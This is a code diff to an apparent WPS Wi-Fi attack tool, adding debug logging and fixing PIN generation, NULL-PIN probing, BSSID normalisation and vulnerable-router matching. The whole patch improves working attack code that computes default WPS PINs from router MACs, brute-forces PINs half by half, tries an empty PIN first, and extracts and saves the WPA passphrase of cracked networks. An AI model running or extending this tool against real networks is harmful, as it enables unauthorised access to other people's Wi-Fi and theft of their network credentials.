@@ -11,6 +11,8 @@ import codecs
 import socket
 import pathlib
 import time
+import logging
+import traceback
 from datetime import datetime
 import collections
 import statistics
@@ -19,6 +21,29 @@ import hashlib
 import base64
 from pathlib import Path
 from typing import Dict
+
+# ── FARHAN-Shot diagnostic logger ─────────────────────────────────────────────
+_LOG_FILE = os.path.join(os.path.dirname(os.path.realpath(__file__)), 'farhan_shot.log')
+
+def _setup_logger():
+    """Configure file + console logging for the session."""
+    logger = logging.getLogger('farhan_shot')
+    logger.setLevel(logging.DEBUG)
+    if logger.handlers:          # already configured — don't add duplicate handlers
+        return logger
+    fmt = logging.Formatter('[%(asctime)s] %(levelname)-7s %(message)s', '%H:%M:%S')
+    # File handler — always DEBUG level, keeps full trace
+    try:
+        fh = logging.FileHandler(_LOG_FILE, encoding='utf-8')
+        fh.setLevel(logging.DEBUG)
+        fh.setFormatter(fmt)
+        logger.addHandler(fh)
+    except OSError:
+        pass   # read-only filesystem — degrade gracefully
+    return logger
+
+log = _setup_logger()
+# ── End logger setup ───────────────────────────────────────────────────────────
 # --- Inbuilt color definitions (from colors.py) ---
 red = "\033[1;31m"
 green = "\033[1;32m"
@@ -476,21 +501,42 @@ class WPSpin:
         """
         mac = NetworkAddress(mac)
         if algo not in self.algos:
+            log.error('generate: unknown algo %r', algo)
             raise ValueError(f'{err} Invalid WPS pin algorithm')
         algo_entry = self.algos[algo]
-        # ALGO_MACSN: pass mac integer + empty serial number (no SN from WPS scan)
-        if algo_entry['mode'] == self.ALGO_MACSN:
-            pin = algo_entry['gen'](mac, '')
-        else:
-            pin = algo_entry['gen'](mac)
-        # If the generator already returned a string (pre-formatted with checksum
-        # or an empty placeholder), return it directly — do NOT run the integer
-        # checksum pipeline on it, which would raise a TypeError.
+        try:
+            # ALGO_MACSN: pass mac integer + empty serial number (no SN from WPS scan)
+            if algo_entry['mode'] == self.ALGO_MACSN:
+                pin = algo_entry['gen'](mac, '')
+            else:
+                pin = algo_entry['gen'](mac)
+        except Exception as exc:
+            log.error('generate: algo %r raised %s — %s', algo, type(exc).__name__, exc)
+            log.debug(traceback.format_exc())
+            return None
+        # If the generator returned a string (pre-formatted with checksum, or an
+        # empty placeholder for NULL PIN), return it directly — do NOT run the
+        # integer checksum pipeline, which would raise TypeError.
         if isinstance(pin, str):
+            log.debug('generate: algo=%-20s mac=%s pin=%r (string, returned as-is)',
+                      algo, mac.string, pin)
             return pin
-        pin = pin % 10000000
-        pin = str(pin) + str(self.checksum(pin))
-        return pin.zfill(8)
+        # ── 8-digit integers already encode the checksum ──────────────────────
+        # Static DB entries like pinTLWR741N return a complete 8-digit WPS PIN
+        # (e.g. 66870913). Applying % 10000000 would corrupt it.  Detect by
+        # value size: a raw 7-digit base never exceeds 9999999; anything ≥
+        # 10000000 is already the full PIN.
+        if pin >= 10000000:
+            result = str(pin).zfill(8)
+            log.debug('generate: algo=%-20s mac=%s pin=%s (8-digit, returned as-is)',
+                      algo, mac.string, result)
+            return result
+        # Standard pipeline: reduce to 7 digits then append WPS checksum digit
+        pin7 = pin % 10000000
+        result = str(pin7) + str(self.checksum(pin7))
+        result = result.zfill(8)
+        log.debug('generate: algo=%-20s mac=%s pin=%s', algo, mac.string, result)
+        return result
 
     def getAll(self, mac, get_static=True):
         """
@@ -514,7 +560,9 @@ class WPSpin:
 
     def getList(self, mac, get_static=True):
         """
-        Get all WPS pin's for single MAC as list
+        Get all WPS pin's for single MAC as list.
+        Skips any algo that returns None (generation error).
+        Empty string '' (NULL PIN) is kept — it is a legitimate WPS PIN.
         """
         res = []
         for ID, algo in self.algos.items():
@@ -522,54 +570,85 @@ class WPSpin:
                 continue
             if algo['mode'] == self.ALGO_STATIC and not get_static:
                 continue
-            res.append(self.generate(ID, mac))
+            pin = self.generate(ID, mac)
+            if pin is None:
+                log.warning('getList: algo %s returned None for %s — skipping', ID, mac)
+                continue
+            res.append(pin)
         return res
 
     def getSuggested(self, mac):
         """
-        Get all suggested WPS pin's for single MAC
+        Get all suggested WPS pin's for single MAC.
+        Returns a list of dicts: {id, name, pin}.
+        NULL PIN (empty string '') is included and labelled clearly.
         """
         algos = self._suggest(mac)
+        log.debug('getSuggested: MAC=%s, algos=%s', mac, algos)
         res = []
         for ID in algos:
             algo = self.algos[ID]
-            item = {}
-            item['id'] = ID
+            item = {'id': ID}
             if algo['mode'] == self.ALGO_STATIC_DB:
                 # Expand CSV-backed static PINs into individual entries
                 for static_pin in self.algos['pinGeneric']['static']:
                     if static_pin:
                         res.append({'id': 'pinGeneric', 'name': 'Static PIN (DB)', 'pin': static_pin})
             elif algo['mode'] == self.ALGO_STATIC:
+                pin = self.generate(ID, mac)
+                if pin is None:
+                    log.warning('getSuggested: algo %s returned None for %s', ID, mac)
+                    continue
                 item['name'] = 'Static PIN — ' + algo['name']
-                item['pin'] = self.generate(ID, mac)
+                item['pin'] = pin
                 res.append(item)
             else:
+                pin = self.generate(ID, mac)
+                if pin is None:
+                    log.warning('getSuggested: algo %s returned None for %s', ID, mac)
+                    continue
                 item['name'] = algo['name']
-                item['pin'] = self.generate(ID, mac)
+                # Show NULL PIN label so the user can identify it in the menu
+                item['pin'] = pin if pin != '' else ''
+                if pin == '':
+                    item['name'] = algo['name'] + '  [NULL / empty PIN]'
                 res.append(item)
+        # Clear CSV cache — _suggest() rebuilds it on next invocation
         self.algos['pinGeneric']['static'].clear()
+        log.debug('getSuggested: result for %s = %d entries', mac, len(res))
         return res
 
     def getSuggestedList(self, mac):
         """
         Get all suggested WPS pin's for single MAC as list.
         CSV-backed (ALGO_STATIC_DB) entries are expanded directly;
-        computed algos are generated normally; empty results are skipped.
+        computed algos are generated normally.
+
+        IMPORTANT: empty string '' is a valid NULL PIN — do NOT skip it.
+        Only skip None (generation error) and non-string/non-empty garbage.
         """
         algos = self._suggest(mac)
+        log.debug('getSuggestedList: MAC=%s, suggested algos=%s', mac, algos)
         res = []
         for algo_id in algos:
             algo = self.algos[algo_id]
             if algo['mode'] == self.ALGO_STATIC_DB:
                 # Expand static CSV pins directly — do NOT call generate()
-                res.extend(p for p in self.algos['pinGeneric']['static'] if p)
+                for p in self.algos['pinGeneric']['static']:
+                    if p:           # skip genuinely empty CSV rows
+                        res.append(p)
+                        log.debug('getSuggestedList: pinGeneric CSV pin=%s', p)
             else:
                 pin = self.generate(algo_id, mac)
-                if pin:  # skip empty placeholders (e.g. pinEmpty on miss)
-                    res.append(pin)
-        # Clear CSV cache so it is fresh for the next MAC lookup
+                # ── NULL PIN guard: empty string '' IS valid — only skip None ──
+                if pin is None:
+                    log.warning('getSuggestedList: algo %s returned None for %s', algo_id, mac)
+                    continue
+                res.append(pin)
+                log.debug('getSuggestedList: algo=%-20s pin=%r', algo_id, pin)
+        # Clear CSV cache — _suggest() will rebuild it on next call
         self.algos['pinGeneric']['static'].clear()
+        log.debug('getSuggestedList: final list for %s → %s', mac, res)
         return res
 
     def getLikely(self, mac):
@@ -598,9 +677,13 @@ class WPSpin:
         Get algos suggestions for single MAC
         Returns the algo ID
         """
+        # ── Always clear CSV cache first so previous MAC's PINs never bleed in ──
+        self.algos['pinGeneric']['static'].clear()
         # Load CSV-backed static PINs before stripping MAC colons
         pins_csv = os.path.join(os.path.dirname(os.path.realpath(__file__)), 'pins.csv')
         self.append_from_pin_csv(pins_csv, mac)
+        log.debug('_suggest: MAC=%s, CSV static PINs loaded: %s',
+                  mac, self.algos['pinGeneric']['static'])
 
         mac = mac.replace(':', '').upper()
         algorithms = {
@@ -739,6 +822,7 @@ class WPSpin:
         # If CSV database returned any static PINs for this MAC, add pinGeneric
         if self.algos['pinGeneric']['static']:
             res.append('pinGeneric')
+        log.debug('_suggest: MAC=%s matched algos=%s', mac, res)
         return res
 
     def pin24(self, mac):
@@ -1442,6 +1526,8 @@ class Companion:
     def __saveResult(self, bssid, essid, wps_pin, wpa_psk):
         if not os.path.exists(self.reports_dir):
             os.makedirs(self.reports_dir)
+        # Normalise BSSID to uppercase so it matches WiFiScanner's stored-lookup
+        bssid = bssid.strip().upper()
         filename = self.reports_dir + 'stored'
         dateStr = datetime.now().strftime("%d.%m.%Y %H:%M")
         with open(filename + '.txt', 'a', encoding='utf-8') as file:
@@ -1465,31 +1551,38 @@ class Companion:
 
     def __prompt_wpspin(self, bssid):
         pins = self.generator.getSuggested(bssid)
+        log.debug('__prompt_wpspin: %d PINs for %s', len(pins), bssid)
         if len(pins) > 1:
             print(f'{info} PINs generated for {bssid}:')
-            print('{:<3} {:<10} {:<}'.format('#', 'PIN', 'Name'))
-            for i, pin in enumerate(pins):
+            print('{:<3} {:<12} {:<}'.format('#', 'PIN', 'Name'))
+            for i, entry in enumerate(pins):
                 number = '{})'.format(i + 1)
-                line = '{:<3} {:<10} {:<}'.format(
-                    number, pin['pin'], pin['name'])
+                # NULL PIN (empty string) is a real attack — display it clearly
+                display_pin = entry['pin'] if entry['pin'] != '' else '(empty)'
+                line = '{:<3} {:<12} {:<}'.format(number, display_pin, entry['name'])
                 print(line)
-            while 1:
+            while True:
                 pinNo = input(f'{ask} Select the PIN: ')
                 try:
-                    if int(pinNo) in range(1, len(pins)+1):
-                        pin = pins[int(pinNo) - 1]['pin']
+                    choice = int(pinNo)
+                    if choice in range(1, len(pins) + 1):
+                        pin = pins[choice - 1]['pin']
                     else:
                         raise IndexError
-                except Exception:
-                    print(f'{err} Invalid number')
+                except (ValueError, IndexError):
+                    print(f'{err} Invalid number — enter 1 to {len(pins)}')
                 else:
                     break
         elif len(pins) == 1:
-            pin = pins[0]
-            print(info + ' The only probable PIN is selected:', pin['name'])
-            pin = pin['pin']
+            entry = pins[0]
+            display_pin = entry['pin'] if entry['pin'] != '' else '(empty)'
+            print(info + ' The only probable PIN is selected: {} — {}'.format(
+                entry['name'], display_pin))
+            pin = entry['pin']
         else:
+            log.debug('__prompt_wpspin: no suggested PINs for %s, prompting manual entry', bssid)
             return None
+        log.debug('__prompt_wpspin: selected pin=%r for %s', pin, bssid)
         return pin
 
     def __wps_connection(self, bssid=None, pin=None, pixiemode=False, pbc_mode=False, verbose=None):
@@ -1506,11 +1599,15 @@ class Companion:
                 print(f"{info} Starting WPS push button connection…")
                 cmd = 'WPS_PBC'
         else:
-            print(f"{info} Trying PIN '{pin}'…")
+            # NULL PIN is a valid attempt — display it clearly
+            display_pin = repr(pin) if pin == '' else "'{}'".format(pin)
+            print(f"{info} Trying PIN {display_pin}…")
             cmd = f'WPS_REG {bssid} {pin}'
+        log.debug('__wps_connection: cmd=%r pixiemode=%s', cmd, pixiemode)
         r = self.sendAndReceive(cmd)
         if 'OK' not in r:
             self.connection_status.status = 'WPS_FAIL'
+            log.warning('__wps_connection: cmd %r → not OK, response=%r', cmd, r)
             print(self._explain_wpas_not_ok_status(cmd, r))
             return False
 
@@ -1519,10 +1616,13 @@ class Companion:
             if not res:
                 break
             if self.connection_status.status == 'WSC_NACK':
+                log.debug('__wps_connection: WSC_NACK received')
                 break
             elif self.connection_status.status == 'GOT_PSK':
+                log.info('__wps_connection: GOT_PSK — PIN %r accepted by %s', pin, bssid)
                 break
             elif self.connection_status.status == 'WPS_FAIL':
+                log.debug('__wps_connection: WPS_FAIL')
                 break
 
         self.sendOnly('WPS_CANCEL')
@@ -1530,6 +1630,8 @@ class Companion:
 
     def single_connection(self, bssid=None, ssid=None, pin=None, pixiemode=False, pbc_mode=False, showpixiecmd=False,
                           pixieforce=False, store_pin_on_fail=False):
+        log.info('single_connection: bssid=%s pin=%r pixiemode=%s pbc=%s',
+                 bssid, pin, pixiemode, pbc_mode)
         if pin is None:
             if pixiemode:
                 try:
@@ -1539,13 +1641,17 @@ class Companion:
                         t_pin = file.readline().strip()
                         if input('[?] Use previously calculated PIN {}? [n/Y] '.format(t_pin)).lower() != 'n':
                             pin = t_pin
+                            log.debug('single_connection: using saved pixie PIN=%r', pin)
                         else:
                             raise FileNotFoundError
                 except FileNotFoundError:
                     pin = self.generator.getLikely(bssid) or '12345670'
+                    log.debug('single_connection: getLikely PIN=%r', pin)
             elif not pbc_mode:
                 # If not pixiemode, ask user to select a pin from the list
                 pin = self.__prompt_wpspin(bssid) or '12345670'
+                log.debug('single_connection: prompt selected PIN=%r', pin)
+        log.info('single_connection: using PIN=%r for %s', pin, bssid)
         if pbc_mode:
             self.__wps_connection(bssid, pbc_mode=pbc_mode)
             bssid = self.connection_status.bssid
@@ -1560,6 +1666,8 @@ class Companion:
         else:
             self.__wps_connection(bssid, pin, pixiemode)
 
+        log.info('single_connection: result status=%s for %s',
+                 self.connection_status.status, bssid)
         if self.connection_status.status == 'GOT_PSK':
             self.__credentialPrint(pin, self.connection_status.wpa_psk, self.connection_status.essid)
             if self.save_result:
@@ -1661,14 +1769,20 @@ class Companion:
         return False
 
     def smart_bruteforce(self, bssid, start_pin=None, delay=None):
+        log.info('smart_bruteforce: starting for bssid=%s start_pin=%r delay=%s',
+                 bssid, start_pin, delay)
         # ── NULL PIN probe ────────────────────────────────────────────────────
         # Try empty-string PIN first; some routers (Huawei HG, ZTE HG, Realtek)
         # accept a blank WPS PIN. Must run BEFORE the half-by-half loop.
         # Ref: https://github.com/chickendrop89/OneShot-Extended (companion.py)
         print(f'{info} Probing NULL PIN first…')
+        log.debug('smart_bruteforce: probing NULL PIN for %s', bssid)
         self.single_connection(bssid, pin='')
         if self.connection_status.status == 'GOT_PSK':
+            log.info('smart_bruteforce: NULL PIN succeeded for %s', bssid)
             return
+        log.debug('smart_bruteforce: NULL PIN did not succeed, status=%s',
+                  self.connection_status.status)
         # ─────────────────────────────────────────────────────────────────────
 
         if (not start_pin) or (len(start_pin) < 4):
@@ -1678,6 +1792,7 @@ class Companion:
                 with open(filename, 'r') as file:
                     if input('[?] Restore previous session for {}? [n/Y] '.format(bssid)).lower() != 'n':
                         mask = file.readline().strip()
+                        log.info('smart_bruteforce: restored session mask=%r', mask)
                     else:
                         raise FileNotFoundError
             except FileNotFoundError:
@@ -1685,16 +1800,19 @@ class Companion:
         else:
             mask = start_pin[:7]
 
+        log.info('smart_bruteforce: starting half-by-half loop, mask=%r', mask)
         try:
             self.bruteforce = BruteforceStatus()
             self.bruteforce.mask = mask
             if len(mask) == 4:
                 f_half = self.__first_half_bruteforce(bssid, mask, delay)
+                log.debug('smart_bruteforce: first half result=%r', f_half)
                 if f_half and (self.connection_status.status != 'GOT_PSK'):
                     self.__second_half_bruteforce(bssid, f_half, '001', delay)
             elif len(mask) == 7:
                 f_half = mask[:4]
                 s_half = mask[4:]
+                log.debug('smart_bruteforce: resuming second half f=%s s=%s', f_half, s_half)
                 self.__second_half_bruteforce(bssid, f_half, s_half, delay)
             raise KeyboardInterrupt
         except KeyboardInterrupt:
@@ -1703,6 +1821,7 @@ class Companion:
             with open(filename, 'w') as file:
                 file.write(self.bruteforce.mask)
             print('[i] Session saved in {}'.format(filename))
+            log.info('smart_bruteforce: session saved, mask=%r', self.bruteforce.mask)
             if args.loop:
                 raise KeyboardInterrupt
 
@@ -1766,21 +1885,29 @@ class WiFiScanner:
         self.interface = interface
         self.vuln_list = vuln_list
 
-        reports_fname = os.path.dirname(os.path.realpath(__file__)) + '/reports/stored.csv'
+        reports_dir = os.path.dirname(os.path.realpath(__file__)) + '/reports/'
+        reports_fname = reports_dir + 'stored.csv'
+        # Ensure the reports/ directory exists so first-run save works
+        if not os.path.exists(reports_dir):
+            try:
+                os.makedirs(reports_dir)
+            except OSError:
+                pass
         try:
             with open(reports_fname, 'r', newline='', encoding='utf-8', errors='replace') as file:
                 csvReader = csv.reader(file, delimiter=';', quoting=csv.QUOTE_ALL)
-                # Skip header
+                # Skip header row
                 next(csvReader)
                 self.stored = []
                 for row in csvReader:
-                    self.stored.append(
-                        (
-                            row[1],   # BSSID
-                            row[2]    # ESSID
+                    if len(row) >= 3:
+                        self.stored.append(
+                            (
+                                row[1].strip().upper(),   # BSSID normalised to uppercase
+                                row[2]                    # ESSID
+                            )
                         )
-                    )
-        except FileNotFoundError:
+        except (FileNotFoundError, StopIteration):
             self.stored = []
 
     def iw_scanner(self) -> Dict[int, dict]:
@@ -1794,7 +1921,8 @@ class WiFiScanner:
                         'Model': '',
                         'Model number': '',
                         'Device name': '',
-                        'ESSID': ''
+                        'ESSID': '',
+                        'Level': 0,     # default in case signal line is missing/malformed
                      }
                 )
             networks[-1]['BSSID'] = result.group(1).upper()
@@ -1838,7 +1966,10 @@ class WiFiScanner:
             networks[-1]['WPS'] = result.group(1)
 
         def handle_wpsLocked(line, result, networks):
-            flag = int(result.group(1), 16)
+            try:
+                flag = int(result.group(1), 16)
+            except ValueError:
+                flag = 0
             if flag:
                 networks[-1]['WPS locked'] = True
 
@@ -1867,7 +1998,7 @@ class WiFiScanner:
             re.compile(r'(RSN):\t [*] Version: (\d+)'): handle_securityType,
             re.compile(r'(WPA):\t [*] Version: (\d+)'): handle_securityType,
             re.compile(r'WPS:\t [*] Version: (([0-9]*[.])?[0-9]+)'): handle_wps,
-            re.compile(r' [*] AP setup locked: (0x[0-9]+)'): handle_wpsLocked,
+            re.compile(r'\s*[*]\s+AP setup locked:\s*(0x[0-9a-fA-F]+)'): handle_wpsLocked,
             re.compile(r' [*] Model: (.*)'): handle_model,
             re.compile(r' [*] Model Number: (.*)'): handle_modelNumber,
             re.compile(r' [*] Device name: (.*)'): handle_deviceName
@@ -1934,32 +2065,53 @@ class WiFiScanner:
         network_list_items = list(network_list.items())
         if args.reverse_scan:
             network_list_items = network_list_items[::-1]
+
+        # Pre-build a lowercase set of all vuln DB entries for fast, case-insensitive lookup
+        vuln_set_lower = {v.strip().lower() for v in self.vuln_list} if self.vuln_list else set()
+
         for n, network in network_list_items:
             number = f'{n}| '
-            model = '{} {}'.format(network['Model'], network['Model number'])
-            essid = truncateStr(network['ESSID'], 25)
-            deviceName = truncateStr(network['Device name'], 27)
-            # WPS field stores the actual version string advertised by the AP ('1.0', '2.0', etc.)
-            wps_ver = network.get('WPS', '?') if network.get('WPS') else '?'
+            model_str    = network['Model'].strip()
+            model_num    = network['Model number'].strip()
+            device_name  = network['Device name'].strip()
+            # Build the combined model string that most vuln DB entries use
+            model_combined = '{} {}'.format(model_str, model_num).strip()
+
+            essid      = truncateStr(network['ESSID'], 25)
+            deviceDisp = truncateStr(device_name, 27)
+            # WPS field stores the version string the AP actually advertised
+            wps_ver = network['WPS'] if network.get('WPS') else '?'
+
             line = '{:<4} {:<18} {:<25} {:<8} {:<4} {:<5} {:<27} {:<}'.format(
                 number, network['BSSID'], essid,
                 network['Security type'], network['Level'],
-                wps_ver, deviceName, model
-                )
-            # Exact match against vuln DB — model string OR device name must appear verbatim
-            # in vulnwsc.txt. No fuzzy/substring matching to avoid false positives.
-            is_vuln = self.vuln_list and (
-                model.strip() in self.vuln_list
-                or network['Device name'].strip() in self.vuln_list
+                wps_ver, deviceDisp, model_combined
             )
-            if (network['BSSID'], network['ESSID']) in self.stored:
-                print(colored(line, color='yellow'))
+
+            # ── Vulnerability check (case-insensitive, multi-strategy) ───────────
+            # Try every sensible combination so we catch APs that advertise their
+            # model in different field arrangements.
+            def _in_vuln(s):
+                return bool(s) and s.lower() in vuln_set_lower
+
+            is_vuln = vuln_set_lower and any([
+                _in_vuln(model_combined),          # "Archer C2 1.0"
+                _in_vuln(model_str),               # "Archer C2"
+                _in_vuln(device_name),             # Device name field
+                _in_vuln('{} {}'.format(device_name, model_num).strip()),  # device+number
+            ])
+            # ─────────────────────────────────────────────────────────────────────
+
+            # BSSID is stored uppercase; normalise network BSSID for comparison
+            bssid_norm = network['BSSID'].upper()
+            if (bssid_norm, network['ESSID']) in self.stored:
+                print(colored(line, color='yellow'))    # already cracked
             elif network['WPS locked']:
-                print(colored(line, color='red'))
+                print(colored(line, color='red'))       # WPS locked by AP
             elif is_vuln:
-                print(colored(line, color='green'))
+                print(colored(line, color='green'))     # in vuln DB — Pixie Dust likely
             elif wps_ver == '1.0':
-                # WPS 1.0 advertised by AP — higher bruteforce success rate
+                # WPS 1.0 advertised by AP → bruteforce has higher success rate
                 # Ref: https://github.com/chickendrop89/OneShot-Extended (scanner.py)
                 print(colored(line, color='dark_green'))
             else:
